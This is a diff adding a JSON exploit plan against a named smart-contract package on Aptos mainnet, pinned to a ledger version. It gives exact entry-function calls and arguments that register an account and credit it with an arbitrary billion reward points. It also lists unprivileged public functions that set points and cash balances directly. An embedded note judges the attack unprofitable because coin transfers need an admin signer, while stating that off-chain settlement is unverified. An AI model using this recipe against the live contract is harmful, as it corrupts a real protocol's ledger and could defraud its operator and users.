@@ -1,0 +1,37 @@
+{
+  "chain": "Aptos mainnet (chain id 1)",
+  "package": "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266",
+  "pinned_ledger_version": "8707924571",
+  "note": "NO-GO: these entry calls only inflate on-chain point/cash ledger balances. All coin-moving functions (claim_rewards, convert, direct_admin_transfer_coins, transfer_coins_generic) require an admin signer; protocol has 0 USDT/USDC and 0.316 APT total (0.3160718 APT). Off-chain BFF settlement is UNVERIFIED.",
+  "entry_calls": [
+    {
+      "step": 1,
+      "function_id": "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::account_setup::santa_register",
+      "type_args": [],
+      "args": ["string:santa_exploit"],
+      "preconditions": ["account exists on Aptos", "no existing InitializationData/PendingInitialization"]
+    },
+    {
+      "step": 2,
+      "function_id": "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::event_store::santa_points",
+      "type_args": [],
+      "args": [
+        "u64:[1000000000]",
+        "string:[\"exp_evt_1\"]",
+        "u8:[1]",
+        "u8:[1]",
+        "string:[\"browsing reward\"]",
+        "u64:[<ledger_timestamp_microseconds>]",
+        "string:[\"batch_1\"]"
+      ],
+      "effect": "RewardAccount.points_balance/AccountData.points_balance += arbitrary chosen points * tier multiplier; 0 coins moved"
+    }
+  ],
+  "alternative_unprivileged_public_setters": [
+    "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::reward_account::set_points_balance(address,u64)",
+    "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::reward_account::set_cash_balance(address,u64)",
+    "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::account_common::add_points(address,u64)",
+    "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::account_common::add_cash(address,u64)",
+    "0xa9bb3bd182a7b4d632c24299cbd0435450aca66a2180c1617ee823a66ec37266::reward_management::award_verification_bonus(address)"
+  ]
+}
